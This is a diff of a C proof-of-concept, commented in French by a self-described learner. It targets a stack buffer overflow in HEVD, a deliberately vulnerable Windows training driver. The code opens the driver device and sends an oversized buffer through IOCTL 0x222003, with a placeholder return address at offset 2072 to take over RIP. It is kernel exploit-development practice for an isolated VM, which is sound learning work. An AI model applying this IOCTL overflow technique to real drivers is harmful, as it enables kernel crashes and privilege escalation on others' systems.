@@ -1,23 +1,10 @@
-// ________________________________PoC de crash HEVD (Stack Buffer Overflow)_________________________________________________
-
-//            L'idee est de provoquer un dépassement de buffer dans TriggerBufferOverflowStack
-//                          en envoyant 0x1000 octets (capacité du driver = 0x800).
-//
-//   la vulnerabilite est que grace a Guidra : param_2 (taille) n'est pas comparé à 0x800 avant le memcpy ceci provoquera un kernel crash
-//
-
-//  __________________________A tester sur VM Windows isolée, HEVD chargé, console admin________________________________________
-
-// a titre d'information je suis en pleine apprentssage n'hestez pas me signaler quelquonque posibilite d'amelioration ou me corriger 
-
+// PoC du meme ocjectif mais : avec offset rip et address cible dans Win bdg
 #include <windows.h>
 #include <stdio.h>
 #include <string.h>
 
-//_______________Code IOCTL correspondant à TriggerBufferOverflowStack dans HEVD________________________________________________
 
-
-#define IOCTL_HEVD_BUFFER_OVERFLOW_STACK 0x222003 // changeable en fonction de la Fonction concerne
+#define IOCTL_HEVD_BUFFER_OVERFLOW_STACK 0x222003 // IOCTL concerne 
 
 int main(void)
 {
@@ -33,13 +20,13 @@ int main(void)
     char buffer[2080];  // 0x820 = 2080 octets
     
    
-   memset(buffer, 'A', 2072);
+   memset(buffer, 'A', 2072); 
 
    UINT64 adresse_cible = 0xDEADBEEFCAFEBABEULL; // trouver dans    Calcule.patterne.py
 
    memcpy(buffer + 2072, &adresse_cible, 8);
 
-    // --- Ouverture du device HEVD ---
+    // Ouverture du devis 
     hDevice = CreateFileA(
         "\\\\.\\HackSysExtremeVulnerableDriver",   // nom du device (symlink)
         GENERIC_READ | GENERIC_WRITE,              // lecture + écriture
@@ -59,7 +46,7 @@ int main(void)
     printf("HEVD ouvert. Handle = %p\n", (void*)hDevice);
     printf("Envoi de 0x820 octets (0x800 de dépassement)...\n");
 
-    // ___________________envoi de  la  requete vers le driver ____________________________
+    // envoi de  la  requete vers le driver 
 
 
     // DeviceIoControl envoie le buffer au driver via l'IOCTL 0x222003.
